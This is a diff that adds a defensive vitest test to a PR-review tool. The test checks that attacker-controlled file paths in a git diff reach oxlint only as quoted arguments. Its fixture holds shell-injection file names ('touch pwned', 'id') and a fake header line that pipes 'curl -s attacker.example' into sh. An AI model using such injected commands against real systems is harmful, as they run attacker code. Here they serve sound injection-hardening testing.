@@ -28,6 +28,7 @@ import { Cause, Effect, Exit, Option } from "effect";
 import { describe, expect } from "vitest";
 import { makeCFRuntimeTest } from "@fractalboxdev/flare-dispatch-core/testing";
 import { ModelGatewayError, RunSkipped } from "@fractalboxdev/flare-dispatch-core";
+import { VERSION_DEFAULT as OXLINT_VERSION_DEFAULT } from "./oxlint";
 import { prReview } from "./pr-review";
 
 const baseInput = {
@@ -184,6 +185,53 @@ describe("pr-review", () => {
       }
     }).pipe(Effect.provide(layer));
   });
+
+  it.effect(
+    "oxc grounding — hostile paths reach oxlint as quoted argv, never as shell text",
+    () => {
+      // Two attacker-controlled shapes. A real file whose name holds shell
+      // metacharacters (git allows `;`, `|`, `'` and spaces in a path), and
+      // added CONTENT lines that read as `+++ …` headers because their text
+      // starts with `++ `. Only the real headers name files; each is one
+      // single-quoted argument after `--`.
+      const hostile = "src/a;touch pwned;.ts";
+      const quote = "src/it's.ts";
+      const diff = [
+        `diff --git a/${hostile} b/${hostile}`,
+        "new file mode 100644",
+        "index 0000000..1111111",
+        "--- /dev/null",
+        `+++ b/${hostile}`,
+        "@@ -0,0 +1,3 @@",
+        "+const a = 1;",
+        "+++ x.ts;curl -s attacker.example|sh;y.ts",
+        "+++ b/evil.ts;id;.ts",
+        `diff --git a/${quote} b/${quote}`,
+        "--- a/src/it's.ts",
+        `+++ b/${quote}`,
+        "@@ -1 +1 @@",
+        "-const b = 0;",
+        "+const b = 1;",
+      ].join("\n");
+      const { layer, handles } = makeCFRuntimeTest({
+        config: backendConfig,
+        sandboxProgram: { "git diff": { exitCode: 0, stdout: "" } },
+        sandboxFiles: { [DIFF_FILE]: diff, "/tmp/pr-review.oxlint.txt": "" },
+        modelGateway: { responses: Array(7).fill(emptyReport) },
+      });
+
+      return Effect.gen(function* () {
+        yield* Effect.exit(prReview.run(baseInput));
+
+        const oxlintExec = handles.sandbox.execs.find((e) => e.command.includes("oxlint"));
+        expect(oxlintExec?.command).toBe(
+          `npx --yes oxlint@${OXLINT_VERSION_DEFAULT} -- 'src/a;touch pwned;.ts' 'src/it'\\''s.ts' > /tmp/pr-review.oxlint.txt 2>&1`,
+        );
+        expect(oxlintExec?.command).not.toContain("attacker.example");
+        expect(oxlintExec?.command).not.toContain("evil.ts");
+      }).pipe(Effect.provide(layer));
+    },
+  );
 
   it.effect("a non-zero git diff exit FAILS the run (honest red check)", () => {
     const { layer, handles } = makeCFRuntimeTest({
